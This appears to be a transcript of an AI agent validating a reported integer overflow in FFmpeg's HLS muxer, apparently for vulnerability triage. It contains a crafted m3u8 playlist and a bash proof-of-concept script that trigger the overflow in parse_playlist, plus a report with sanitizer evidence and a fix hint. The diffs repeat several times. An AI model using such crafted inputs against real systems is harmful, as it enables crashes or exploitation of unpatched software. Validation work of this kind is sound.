+        elif mode not in VALIDATION_MODES:
+            issues.append(f"validation mode {mode!r} is not one of: {', '.join(sorted(VALIDATION_MODES))}")
+
+        harness_required = mode == "library-harness" or is_yes_field(harness_fields.get("harness_used", ""))
+        if harness_required:
+            required_harness_fields = [
+                "harness_necessity",
+                "related_library",
+                "related_library_entrypoint",
+                "harness_design_rationale",
+                "harness_evidence_role",
+            ]
+            for field in required_harness_fields:
+                if is_empty_field(harness_fields.get(field, "")):
+                    issues.append(f"harness report is missing required detail: {field}")
+
+        if not args.allow_pending_text:
+            hits = pending_hits(report_text)
+            if hits:
+                shown = "; ".join(f"line {hit['line']}: {hit['text']}" for hit in hits[:5])
+                suffix = "" if len(hits) <= 5 else f"; plus {len(hits) - 5} more"
+                issues.append(f"report still contains pending placeholder text: {shown}{suffix}")
+
+    run_paths = run_jsons_for(out)
+    runs, run_errors = load_run_jsons(run_paths)
+    issues.extend(run_errors)
+
+    if status in RUN_REQUIRED_STATUSES and not run_paths and not args.allow_external_evidence:
+        issues.append(f"status {status!r} requires at least one captured run JSON under {out / 'runs'}")
+
+    if status == "confirmed" and not args.allow_external_evidence and not has_sanitizer_detection(runs):
+        issues.append("confirmed report has no captured sanitizer-detected run JSON")
+
+    if args.require_runs_for_all and not run_paths:
+        issues.append(f"no captured run JSON under {out / 'runs'}")
+
+    if status in {"skipped", "blocked"} and not run_paths:
+        warnings.append(f"status {status!r} has no captured run; acceptable if the report explains why")
+
+    return {
+        "id": case_data.get("id", ""),
+        "file": record.get("file", ""),
+        "function": record.get("function", ""),
+        "type": record.get("type", ""),
+        "status": status,
+        "mode": mode,
+        "harness": harness_fields,
+        "complete": not issues,
+        "ok": not issues,
+        "issues": issues,
+        "warnings": warnings,
+        "out": str(out),
+        "report": str(report),
+        "zh_report": str(out / "summary.zh.md"),
+        "result_json": str(out / "result.json"),
+        "run_count": len(run_paths),
+        "sanitizer_detected": has_sanitizer_detection(runs),
+        "binary": manifest.get("binary", ""),
+        "repo": manifest.get("repo", ""),
+        "repo_commit": manifest.get("repo_commit", ""),
+    }
+
+diff --git a/row-validation-output/case-003/inputs/poc.m3u8 b/row-validation-output/case-003/inputs/poc.m3u8
+new file mode 100644
+index 0000000000000000000000000000000000000000..de5d21a9706d756e37bd2cc5c3d88ecc6ec1f4f9
+--- /dev/null
++++ b/row-validation-output/case-003/inputs/poc.m3u8
+@@ -0,0 +1,6 @@
++#EXTM3U
++#EXT-X-VERSION:3
++#EXT-X-MEDIA-SEQUENCE:0
++#EXT-X-PROGRAM-DATE-TIME:-2147483648-01-01T00:00:00.000
++#EXTINF:1.000,
++old0.ts
+diff --git a/row-validation-output/case-003/pocs/run_poc.sh b/row-validation-output/case-003/pocs/run_poc.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..a9e884908f98f40697becc32e538006fef293126
+--- /dev/null
++++ b/row-validation-output/case-003/pocs/run_poc.sh
+@@ -0,0 +1,18 @@
++#!/usr/bin/env bash
++set -eu
++
++CASE_DIR="$(cd "$(dirname "$0")/.." && pwd)"
++RUN_DIR="$CASE_DIR/tmp/run-work"
++FFMPEG="/home/kery-qi/yf/ffmpeg/build/ffmpeg"
++
++rm -rf "$RUN_DIR"
++mkdir -p "$RUN_DIR"
++cp "$CASE_DIR/inputs/poc.m3u8" "$RUN_DIR/out.m3u8"
++
++cd "$RUN_DIR"
++"$FFMPEG" -hide_banner -nostdin -y \
++  -f lavfi -i anullsrc=r=8000:cl=mono \
++  -t 0.1 -c:a aac \
++  -hls_flags append_list \
++  -hls_time 1 \
++  out.m3u8
+
+codex
+I’m replacing the template placeholders now. The report will mark the harness fields explicitly as unused because the confirming evidence is the sanitizer-built executable, not a custom linked test binary.
+apply patch
+patch: completed
+/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/reports/case.md
+diff --git a/row-validation-output/case-003/inputs/poc.m3u8 b/row-validation-output/case-003/inputs/poc.m3u8
+new file mode 100644
+index 0000000000000000000000000000000000000000..de5d21a9706d756e37bd2cc5c3d88ecc6ec1f4f9
+--- /dev/null
++++ b/row-validation-output/case-003/inputs/poc.m3u8
+@@ -0,0 +1,6 @@
++#EXTM3U
++#EXT-X-VERSION:3
++#EXT-X-MEDIA-SEQUENCE:0
++#EXT-X-PROGRAM-DATE-TIME:-2147483648-01-01T00:00:00.000
++#EXTINF:1.000,
++old0.ts
+diff --git a/row-validation-output/case-003/pocs/run_poc.sh b/row-validation-output/case-003/pocs/run_poc.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..a9e884908f98f40697becc32e538006fef293126
+--- /dev/null
++++ b/row-validation-output/case-003/pocs/run_poc.sh
+@@ -0,0 +1,18 @@
++#!/usr/bin/env bash
++set -eu
++
++CASE_DIR="$(cd "$(dirname "$0")/.." && pwd)"
++RUN_DIR="$CASE_DIR/tmp/run-work"
++FFMPEG="/home/kery-qi/yf/ffmpeg/build/ffmpeg"
++
++rm -rf "$RUN_DIR"
++mkdir -p "$RUN_DIR"
++cp "$CASE_DIR/inputs/poc.m3u8" "$RUN_DIR/out.m3u8"
++
++cd "$RUN_DIR"
++"$FFMPEG" -hide_banner -nostdin -y \
++  -f lavfi -i anullsrc=r=8000:cl=mono \
++  -t 0.1 -c:a aac \
++  -hls_flags append_list \
++  -hls_time 1 \
++  out.m3u8
+diff --git a/row-validation-output/case-003/reports/case.md b/row-validation-output/case-003/reports/case.md
+index 6af3fa128020ba1fbe207206944565c229bbe3a7..01ce754890773ac86e0f89107654588e383395b2
+--- a/row-validation-output/case-003/reports/case.md
++++ b/row-validation-output/case-003/reports/case.md
+@@ -2,9 +2,9 @@
+ 
+ ## Verdict
+ 
+-- Status: pending
+-- Sanitizer evidence: pending
+-- Reason: pending
++- Status: confirmed
++- Sanitizer evidence: UBSan signed integer overflow in `parse_playlist`
++- Reason: A crafted existing HLS playlist parsed by the sanitizer-built `ffmpeg` executable with `-hls_flags append_list` triggers `y - 1900` in `libavformat/hlsenc.c:1266` with `y == INT_MIN`.
+ 
+ ## Target
+ 
+@@ -12,24 +12,26 @@
+ - Commit: eaddd1d7140bab19e5a4403d3c0f61fe5f59cb75
+ - Worktree dirty at init: True
+ - Binary: /home/kery-qi/yf/ffmpeg/build
+-- Binary SHA-256: None
+-- Sanitizer family: 
++- Confirming executable: /home/kery-qi/yf/ffmpeg/build/ffmpeg
++- Confirming executable SHA-256: ceaffc565e394b09dc5e34c19bfe859c3960692feec0bb5ab4eb527a3f25a8d6
++- Binary SHA-256: Directory input; executable hash listed above
++- Sanitizer family: ASan and UBSan, from the FFmpeg build configuration `-fsanitize=address,undefined`
+ 
+ ## Validation Mode
+ 
+-- Mode: pending
+-- Mode reason: pending
+-- Confirming target: pending
+-- Auxiliary harness used: pending
++- Mode: executable-poc
++- Mode reason: `libavformat/hlsenc.c` is linked into the provided sanitizer-built `ffmpeg` executable, and `parse_playlist` is reached by the HLS muxer when `-hls_flags append_list` reads an existing playlist at the output path.
++- Confirming target: /home/kery-qi/yf/ffmpeg/build/ffmpeg
++- Auxiliary harness used: No
+ 
+ ## Harness Details
+ 
+-- Harness used: pending
+-- Harness necessity: pending
+-- Related library: pending
+-- Related library API/entrypoint: pending
+-- Harness design rationale: pending
+-- Harness evidence role: pending
++- Harness used: No
++- Harness necessity: No harness was needed because the vulnerable muxer path is reachable through the real `ffmpeg` command-line interface.
++- Related library: libavformat, linked into /home/kery-qi/yf/ffmpeg/build/ffmpeg
++- Related library API/entrypoint: HLS muxer initialization through `avformat_write_header`, reached from the `ffmpeg` executable.
++- Harness design rationale: No self-written harness was compiled or used; the PoC script only prepares local input files and runs the sanitizer-built executable.
++- Harness evidence role: None; confirmation is based solely on captured runs of /home/kery-qi/yf/ffmpeg/build/ffmpeg.
+ 
+ ## Workspace
+ 
+@@ -40,7 +42,7 @@
+ - Input directory: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/inputs
+ - Run directory: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/runs
+ - Artifact directory: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/artifacts
+-- Shared read-only artifacts: pending
++- Shared read-only artifacts: source checkout /home/kery-qi/yf/ffmpeg and sanitizer build /home/kery-qi/yf/ffmpeg/build
+ 
+ ## Case
+ 
+@@ -48,32 +50,37 @@
+ - File: libavformat/hlsenc.c
+ - Function: parse_playlist
+ - Type: Integer Overflow
+-- Notes: 
++- Notes: CSV row 3 supplied no extra notes.
+ 
+ ## PoC
+ 
+-- Files: pending
+-- Command: pending
+-- Working directory: pending
+-- Environment: ASAN_OPTIONS/UBSAN_OPTIONS/MSAN_OPTIONS/TSAN_OPTIONS/LSAN_OPTIONS captured in run JSON
+-- Timeout: pending
++- Files: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/inputs/poc.m3u8 and /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/pocs/run_poc.sh
++- Input SHA-256: 2f824db009aff935aa9b15f1afab1f7cbb4174d94a8f763ce575666faedaddfc
++- Command: `/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/pocs/run_poc.sh`
++- Scripted executable command: `/home/kery-qi/yf/ffmpeg/build/ffmpeg -hide_banner -nostdin -y -f lavfi -i anullsrc=r=8000:cl=mono -t 0.1 -c:a aac -hls_flags append_list -hls_time 1 out.m3u8`
++- Working directory: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003
++- Runtime working directory created by script: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/tmp/run-work
++- Environment: validator-captured sanitizer defaults, including `UBSAN_OPTIONS=halt_on_error=1:print_stacktrace=1`
++- Timeout: 20 seconds
+ 
+ ## Evidence
+ 
+-- Run log: pending
+-- Exit code: pending
+-- Sanitizer kind: pending
+-- Relevant excerpt: pending
+-- Relevant stack/source frames: pending
++- Run logs: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/runs/20260603T104834Z.stderr.txt and /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/runs/20260603T104910Z.stderr.txt
++- Run count: 2 captured runs
++- Exit code: 134 in both captured runs
++- Sanitizer kind: UBSan
++- Relevant excerpt: `runtime error: signed integer overflow: -2147483648 - 1900 cannot be represented in type 'int'`
++- Relevant stack/source frames: `parse_playlist` at /home/kery-qi/yf/ffmpeg/build/src/libavformat/hlsenc.c:1266:43, called by `hls_init` at /home/kery-qi/yf/ffmpeg/build/src/libavformat/hlsenc.c:3110:13, then `avformat_write_header`.
++- Source link: /home/kery-qi/yf/ffmpeg/libavformat/hlsenc.c:1266 assigns `program_date_time.tm_year = y - 1900` after parsing `#EXT-X-PROGRAM-DATE-TIME`.
+ 
+ ## Reasoning
+ 
+-pending
++The PoC creates an existing output playlist containing `#EXT-X-PROGRAM-DATE-TIME:-2147483648-01-01T00:00:00.000`. Running the real `ffmpeg` executable with `-hls_flags append_list` makes the HLS muxer call `parse_playlist(s, vs->m3u8_name, vs)` during initialization. The `%d` year parse accepts `-2147483648` as `INT_MIN`, and the subsequent subtraction `y - 1900` overflows a signed `int`. UBSan reports the overflow directly at the suspected function and source line in both captured runs, so this validates the reported integer overflow.
+ 
+ ## Limitations
+ 
+-pending
++The validation used the local ASan+UBSan build only and did not test behavior in an optimized release build without sanitizers. The PoC validates the append-list playlist parsing path for a local file output and does not evaluate other HLS output protocols.
+ 
+ ## Remediation Hint
+ 
+-pending
++Validate the parsed date components before arithmetic and reject out-of-range years before computing `tm_year`. Use a wider type or explicit boundary checks for `y - 1900`, and return `AVERROR_INVALIDDATA` for dates that cannot be represented by `struct tm`.
+
+diff --git a/row-validation-output/case-003/inputs/poc.m3u8 b/row-validation-output/case-003/inputs/poc.m3u8
+new file mode 100644
+index 0000000000000000000000000000000000000000..de5d21a9706d756e37bd2cc5c3d88ecc6ec1f4f9
+--- /dev/null
++++ b/row-validation-output/case-003/inputs/poc.m3u8
+@@ -0,0 +1,6 @@
++#EXTM3U
++#EXT-X-VERSION:3
++#EXT-X-MEDIA-SEQUENCE:0
++#EXT-X-PROGRAM-DATE-TIME:-2147483648-01-01T00:00:00.000
++#EXTINF:1.000,
++old0.ts
+diff --git a/row-validation-output/case-003/pocs/run_poc.sh b/row-validation-output/case-003/pocs/run_poc.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..a9e884908f98f40697becc32e538006fef293126
+--- /dev/null
++++ b/row-validation-output/case-003/pocs/run_poc.sh
+@@ -0,0 +1,18 @@
++#!/usr/bin/env bash
++set -eu
++
++CASE_DIR="$(cd "$(dirname "$0")/.." && pwd)"
++RUN_DIR="$CASE_DIR/tmp/run-work"
++FFMPEG="/home/kery-qi/yf/ffmpeg/build/ffmpeg"
++
++rm -rf "$RUN_DIR"
++mkdir -p "$RUN_DIR"
++cp "$CASE_DIR/inputs/poc.m3u8" "$RUN_DIR/out.m3u8"
++
++cd "$RUN_DIR"
++"$FFMPEG" -hide_banner -nostdin -y \
++  -f lavfi -i anullsrc=r=8000:cl=mono \
++  -t 0.1 -c:a aac \
++  -hls_flags append_list \
++  -hls_time 1 \
++  out.m3u8
+diff --git a/row-validation-output/case-003/reports/case.md b/row-validation-output/case-003/reports/case.md
+index 6af3fa128020ba1fbe207206944565c229bbe3a7..01ce754890773ac86e0f89107654588e383395b2
+--- a/row-validation-output/case-003/reports/case.md
++++ b/row-validation-output/case-003/reports/case.md
+@@ -2,9 +2,9 @@
+ 
+ ## Verdict
+ 
+-- Status: pending
+-- Sanitizer evidence: pending
+-- Reason: pending
++- Status: confirmed
++- Sanitizer evidence: UBSan signed integer overflow in `parse_playlist`
++- Reason: A crafted existing HLS playlist parsed by the sanitizer-built `ffmpeg` executable with `-hls_flags append_list` triggers `y - 1900` in `libavformat/hlsenc.c:1266` with `y == INT_MIN`.
+ 
+ ## Target
+ 
+@@ -12,24 +12,26 @@
+ - Commit: eaddd1d7140bab19e5a4403d3c0f61fe5f59cb75
+ - Worktree dirty at init: True
+ - Binary: /home/kery-qi/yf/ffmpeg/build
+-- Binary SHA-256: None
+-- Sanitizer family: 
++- Confirming executable: /home/kery-qi/yf/ffmpeg/build/ffmpeg
++- Confirming executable SHA-256: ceaffc565e394b09dc5e34c19bfe859c3960692feec0bb5ab4eb527a3f25a8d6
++- Binary SHA-256: Directory input; executable hash listed above
++- Sanitizer family: ASan and UBSan, from the FFmpeg build configuration `-fsanitize=address,undefined`
+ 
+ ## Validation Mode
+ 
+-- Mode: pending
+-- Mode reason: pending
+-- Confirming target: pending
+-- Auxiliary harness used: pending
++- Mode: executable-poc
++- Mode reason: `libavformat/hlsenc.c` is linked into the provided sanitizer-built `ffmpeg` executable, and `parse_playlist` is reached by the HLS muxer when `-hls_flags append_list` reads an existing playlist at the output path.
++- Confirming target: /home/kery-qi/yf/ffmpeg/build/ffmpeg
++- Auxiliary harness used: No
+ 
+ ## Harness Details
+ 
+-- Harness used: pending
+-- Harness necessity: pending
+-- Related library: pending
+-- Related library API/entrypoint: pending
+-- Harness design rationale: pending
+-- Harness evidence role: pending
++- Harness used: No
++- Harness necessity: No harness was needed because the vulnerable muxer path is reachable through the real `ffmpeg` command-line interface.
++- Related library: libavformat, linked into /home/kery-qi/yf/ffmpeg/build/ffmpeg
++- Related library API/entrypoint: HLS muxer initialization through `avformat_write_header`, reached from the `ffmpeg` executable.
++- Harness design rationale: No self-written harness was compiled or used; the PoC script only prepares local input files and runs the sanitizer-built executable.
++- Harness evidence role: None; confirmation is based solely on captured runs of /home/kery-qi/yf/ffmpeg/build/ffmpeg.
+ 
+ ## Workspace
+ 
+@@ -40,7 +42,7 @@
+ - Input directory: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/inputs
+ - Run directory: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/runs
+ - Artifact directory: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/artifacts
+-- Shared read-only artifacts: pending
++- Shared read-only artifacts: source checkout /home/kery-qi/yf/ffmpeg and sanitizer build /home/kery-qi/yf/ffmpeg/build
+ 
+ ## Case
+ 
+@@ -48,32 +50,37 @@
+ - File: libavformat/hlsenc.c
+ - Function: parse_playlist
+ - Type: Integer Overflow
+-- Notes: 
++- Notes: CSV row 3 supplied no extra notes.
+ 
+ ## PoC
+ 
+-- Files: pending
+-- Command: pending
+-- Working directory: pending
+-- Environment: ASAN_OPTIONS/UBSAN_OPTIONS/MSAN_OPTIONS/TSAN_OPTIONS/LSAN_OPTIONS captured in run JSON
+-- Timeout: pending
++- Files: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/inputs/poc.m3u8 and /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/pocs/run_poc.sh
++- Input SHA-256: 2f824db009aff935aa9b15f1afab1f7cbb4174d94a8f763ce575666faedaddfc
++- Command: `/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/pocs/run_poc.sh`
++- Scripted executable command: `/home/kery-qi/yf/ffmpeg/build/ffmpeg -hide_banner -nostdin -y -f lavfi -i anullsrc=r=8000:cl=mono -t 0.1 -c:a aac -hls_flags append_list -hls_time 1 out.m3u8`
++- Working directory: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003
++- Runtime working directory created by script: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/tmp/run-work
++- Environment: validator-captured sanitizer defaults, including `UBSAN_OPTIONS=halt_on_error=1:print_stacktrace=1`
++- Timeout: 20 seconds
+ 
+ ## Evidence
+ 
+-- Run log: pending
+-- Exit code: pending
+-- Sanitizer kind: pending
+-- Relevant excerpt: pending
+-- Relevant stack/source frames: pending
++- Run logs: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/runs/20260603T104834Z.stderr.txt and /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/runs/20260603T104910Z.stderr.txt
++- Run count: 2 captured runs
++- Exit code: 134 in both captured runs
++- Sanitizer kind: UBSan
++- Relevant excerpt: `runtime error: signed integer overflow: -2147483648 - 1900 cannot be represented in type 'int'`
++- Relevant stack/source frames: `parse_playlist` at /home/kery-qi/yf/ffmpeg/build/src/libavformat/hlsenc.c:1266:43, called by `hls_init` at /home/kery-qi/yf/ffmpeg/build/src/libavformat/hlsenc.c:3110:13, then `avformat_write_header`.
++- Source link: /home/kery-qi/yf/ffmpeg/libavformat/hlsenc.c:1266 assigns `program_date_time.tm_year = y - 1900` after parsing `#EXT-X-PROGRAM-DATE-TIME`.
+ 
+ ## Reasoning
+ 
+-pending
++The PoC creates an existing output playlist containing `#EXT-X-PROGRAM-DATE-TIME:-2147483648-01-01T00:00:00.000`. Running the real `ffmpeg` executable with `-hls_flags append_list` makes the HLS muxer call `parse_playlist(s, vs->m3u8_name, vs)` during initialization. The `%d` year parse accepts `-2147483648` as `INT_MIN`, and the subsequent subtraction `y - 1900` overflows a signed `int`. UBSan reports the overflow directly at the suspected function and source line in both captured runs, so this validates the reported integer overflow.
+ 
+ ## Limitations
+ 
+-pending
++The validation used the local ASan+UBSan build only and did not test behavior in an optimized release build without sanitizers. The PoC validates the append-list playlist parsing path for a local file output and does not evaluate other HLS output protocols.
+ 
+ ## Remediation Hint
+ 
+-pending
++Validate the parsed date components before arithmetic and reject out-of-range years before computing `tm_year`. Use a wider type or explicit boundary checks for `y - 1900`, and return `AVERROR_INVALIDDATA` for dates that cannot be represented by `struct tm`.
+
+ERROR: Reconnecting... 1/5
+codex
+The English report is complete. I’m running the required pre-Chinese-report completion check, then I’ll generate `summary.zh.md` and run the final gate that writes `result.json`.
+exec
+/bin/bash -lc 'python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/check_completion.py --out /home/kery-qi/yf/ffmpeg/row-validation-output/case-003' in /home/kery-qi/yf/ffmpeg
+ succeeded in 0ms:
+Completion check: PASS
+Case: case-003
+Status: confirmed
+Validation mode: executable-poc
+Runs: 2
+
+
+diff --git a/row-validation-output/case-003/inputs/poc.m3u8 b/row-validation-output/case-003/inputs/poc.m3u8
+new file mode 100644
+index 0000000000000000000000000000000000000000..de5d21a9706d756e37bd2cc5c3d88ecc6ec1f4f9
+--- /dev/null
++++ b/row-validation-output/case-003/inputs/poc.m3u8
+@@ -0,0 +1,6 @@
++#EXTM3U
++#EXT-X-VERSION:3
++#EXT-X-MEDIA-SEQUENCE:0
++#EXT-X-PROGRAM-DATE-TIME:-2147483648-01-01T00:00:00.000
++#EXTINF:1.000,
++old0.ts
+diff --git a/row-validation-output/case-003/pocs/run_poc.sh b/row-validation-output/case-003/pocs/run_poc.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..a9e884908f98f40697becc32e538006fef293126
+--- /dev/null
++++ b/row-validation-output/case-003/pocs/run_poc.sh
+@@ -0,0 +1,18 @@
++#!/usr/bin/env bash
++set -eu
++
++CASE_DIR="$(cd "$(dirname "$0")/.." && pwd)"
++RUN_DIR="$CASE_DIR/tmp/run-work"
++FFMPEG="/home/kery-qi/yf/ffmpeg/build/ffmpeg"
++
++rm -rf "$RUN_DIR"
++mkdir -p "$RUN_DIR"
++cp "$CASE_DIR/inputs/poc.m3u8" "$RUN_DIR/out.m3u8"
++
++cd "$RUN_DIR"
++"$FFMPEG" -hide_banner -nostdin -y \
++  -f lavfi -i anullsrc=r=8000:cl=mono \
++  -t 0.1 -c:a aac \
++  -hls_flags append_list \
++  -hls_time 1 \
++  out.m3u8
+diff --git a/row-validation-output/case-003/reports/case.md b/row-validation-output/case-003/reports/case.md
+index 6af3fa128020ba1fbe207206944565c229bbe3a7..01ce754890773ac86e0f89107654588e383395b2
+--- a/row-validation-output/case-003/reports/case.md
++++ b/row-validation-output/case-003/reports/case.md
+@@ -2,9 +2,9 @@
+ 
+ ## Verdict
+ 
+-- Status: pending
+-- Sanitizer evidence: pending
+-- Reason: pending
++- Status: confirmed
++- Sanitizer evidence: UBSan signed integer overflow in `parse_playlist`
++- Reason: A crafted existing HLS playlist parsed by the sanitizer-built `ffmpeg` executable with `-hls_flags append_list` triggers `y - 1900` in `libavformat/hlsenc.c:1266` with `y == INT_MIN`.
+ 
+ ## Target
+ 
+@@ -12,24 +12,26 @@
+ - Commit: eaddd1d7140bab19e5a4403d3c0f61fe5f59cb75
+ - Worktree dirty at init: True
+ - Binary: /home/kery-qi/yf/ffmpeg/build
+-- Binary SHA-256: None
+-- Sanitizer family: 
++- Confirming executable: /home/kery-qi/yf/ffmpeg/build/ffmpeg
++- Confirming executable SHA-256: ceaffc565e394b09dc5e34c19bfe859c3960692feec0bb5ab4eb527a3f25a8d6
++- Binary SHA-256: Directory input; executable hash listed above
++- Sanitizer family: ASan and UBSan, from the FFmpeg build configuration `-fsanitize=address,undefined`
+ 
+ ## Validation Mode
+ 
+-- Mode: pending
+-- Mode reason: pending
+-- Confirming target: pending
+-- Auxiliary harness used: pending
++- Mode: executable-poc
++- Mode reason: `libavformat/hlsenc.c` is linked into the provided sanitizer-built `ffmpeg` executable, and `parse_playlist` is reached by the HLS muxer when `-hls_flags append_list` reads an existing playlist at the output path.
++- Confirming target: /home/kery-qi/yf/ffmpeg/build/ffmpeg
++- Auxiliary harness used: No
+ 
+ ## Harness Details
+ 
+-- Harness used: pending
+-- Harness necessity: pending
+-- Related library: pending
+-- Related library API/entrypoint: pending
+-- Harness design rationale: pending
+-- Harness evidence role: pending
++- Harness used: No
++- Harness necessity: No harness was needed because the vulnerable muxer path is reachable through the real `ffmpeg` command-line interface.
++- Related library: libavformat, linked into /home/kery-qi/yf/ffmpeg/build/ffmpeg
++- Related library API/entrypoint: HLS muxer initialization through `avformat_write_header`, reached from the `ffmpeg` executable.
++- Harness design rationale: No self-written harness was compiled or used; the PoC script only prepares local input files and runs the sanitizer-built executable.
++- Harness evidence role: None; confirmation is based solely on captured runs of /home/kery-qi/yf/ffmpeg/build/ffmpeg.
+ 
+ ## Workspace
+ 
+@@ -40,7 +42,7 @@
+ - Input directory: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/inputs
+ - Run directory: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/runs
+ - Artifact directory: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/artifacts
+-- Shared read-only artifacts: pending
++- Shared read-only artifacts: source checkout /home/kery-qi/yf/ffmpeg and sanitizer build /home/kery-qi/yf/ffmpeg/build
+ 
+ ## Case
+ 
+@@ -48,32 +50,37 @@
+ - File: libavformat/hlsenc.c
+ - Function: parse_playlist
+ - Type: Integer Overflow
+-- Notes: 
++- Notes: CSV row 3 supplied no extra notes.
+ 
+ ## PoC
+ 
+-- Files: pending
+-- Command: pending
+-- Working directory: pending
+-- Environment: ASAN_OPTIONS/UBSAN_OPTIONS/MSAN_OPTIONS/TSAN_OPTIONS/LSAN_OPTIONS captured in run JSON
+-- Timeout: pending
++- Files: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/inputs/poc.m3u8 and /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/pocs/run_poc.sh
++- Input SHA-256: 2f824db009aff935aa9b15f1afab1f7cbb4174d94a8f763ce575666faedaddfc
++- Command: `/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/pocs/run_poc.sh`
++- Scripted executable command: `/home/kery-qi/yf/ffmpeg/build/ffmpeg -hide_banner -nostdin -y -f lavfi -i anullsrc=r=8000:cl=mono -t 0.1 -c:a aac -hls_flags append_list -hls_time 1 out.m3u8`
++- Working directory: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003
++- Runtime working directory created by script: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/tmp/run-work
++- Environment: validator-captured sanitizer defaults, including `UBSAN_OPTIONS=halt_on_error=1:print_stacktrace=1`
++- Timeout: 20 seconds
+ 
+ ## Evidence
+ 
+-- Run log: pending
+-- Exit code: pending
+-- Sanitizer kind: pending
+-- Relevant excerpt: pending
+-- Relevant stack/source frames: pending
++- Run logs: /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/runs/20260603T104834Z.stderr.txt and /home/kery-qi/yf/ffmpeg/row-validation-output/case-003/runs/20260603T104910Z.stderr.txt
++- Run count: 2 captured runs
++- Exit code: 134 in both captured runs
++- Sanitizer kind: UBSan
++- Relevant excerpt: `runtime error: signed integer overflow: -2147483648 - 1900 cannot be represented in type 'int'`
++- Relevant stack/source frames: `parse_playlist` at /home/kery-qi/yf/ffmpeg/build/src/libavformat/hlsenc.c:1266:43, called by `hls_init` at /home/kery-qi/yf/ffmpeg/build/src/libavformat/hlsenc.c:3110:13, then `avformat_write_header`.
++- Source link: /home/kery-qi/yf/ffmpeg/libavformat/hlsenc.c:1266 assigns `program_date_time.tm_year = y - 1900` after parsing `#EXT-X-PROGRAM-DATE-TIME`.
+ 
+ ## Reasoning
+ 
+-pending
++The PoC creates an existing output playlist containing `#EXT-X-PROGRAM-DATE-TIME:-2147483648-01-01T00:00:00.000`. Running the real `ffmpeg` executable with `-hls_flags append_list` makes the HLS muxer call `parse_playlist(s, vs->m3u8_name, vs)` during initialization. The `%d` year parse accepts `-2147483648` as `INT_MIN`, and the subsequent subtraction `y - 1900` overflows a signed `int`. UBSan reports the overflow directly at the suspected function and source line in both captured runs, so this validates the reported integer overflow.
+ 
+ ## Limitations
+ 
+-pending
++The validation used the local ASan+UBSan build only and did not test behavior in an optimized release build without sanitizers. The PoC validates the append-list playlist parsing path for a local file output and does not evaluate other HLS output protocols.
+ 
+ ## Remediation Hint
+ 
+-pending
++Validate the parsed date components before arithmetic and reject out-of-range years before computing `tm_year`. Use a wider type or explicit boundary checks for `y - 1900`, and return `AVERROR_INVALIDDATA` for dates that cannot be represented by `struct tm`.
+
+codex
+The first completion check passed with status `confirmed` and mode `executable-poc`. I’m generating the Chinese summary and then running the final required check with `--require-zh-report`.
+exec
+/bin/bash -lc 'python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/generate_zh_report.py --out /home/kery-qi/yf/ffmpeg/row-validation-output/case-003 && python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/check_completion.py --out /home/kery-qi/yf/ffmpeg/row-validation-output/case-003 --require-zh-report' in /home/kery-qi/yf/ffmpeg
+ succeeded in 0ms:
+/home/kery-qi/yf/ffmpeg/row-validation-output/case-003/summary.zh.md
+Completion check: PASS
+Case: case-003
+Status: confirmed
+Validation mode: executable-poc
+Runs: 2
+
+
+diff --git a/row-validation-output/case-003/inputs/poc.m3u8 b/row-validation-output/case-003/inputs/poc.m3u8
+new file mode 100644
+index 0000000000000000000000000000000000000000..de5d21a9706d756e37bd2cc5c3d88ecc6ec1f4f9
+--- /dev/null
++++ b/row-validation-output/case-003/inputs/poc.m3u8
+@@ -0,0 +1,6 @@
++#EXTM3U
++#EXT-X-VERSION:3
++#EXT-X-MEDIA-SEQUENCE:0
++#EXT-X-PROGRAM-DATE-TIME:-2147483648-01-01T00:00:00.000
++#EXTINF:1.000,
++old0.ts
+diff --git a/row-validation-output/case-003/pocs/run_poc.sh b/row-validation-output/case-003/pocs/run_poc.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..a9e884908f98f40697becc32e538006fef293126
+--- /dev/null
++++ b/row-validation-output/case-003/pocs/run_poc.sh
+@@ -0,0 +1,18 @@
++#!/usr/bin/env bash
++set -eu
++
++CASE_DIR="$(cd "$(dirname "$0")/.." && pwd)"
++RUN_DIR="$CASE_DIR/tmp/run-work"
++FFMPEG="/home/kery-qi/yf/ffmpeg/build/ffmpeg"
++
++rm -rf "$RUN_DIR"
++mkdir -p "$RUN_DIR"
++cp "$CASE_DIR/inputs/poc.m3u8" "$RUN_DIR/out.m3u8"
++
++cd "$RUN_DIR"
++"$FFMPEG" -hide_banner -nostdin -y \
++  -f lavfi -i anullsrc=r=8000:cl=mono \
++  -t 0.1 -c:a aac \
++  -hls_flags append_list \
++  -hls_time 1 \
++  out.m3u8
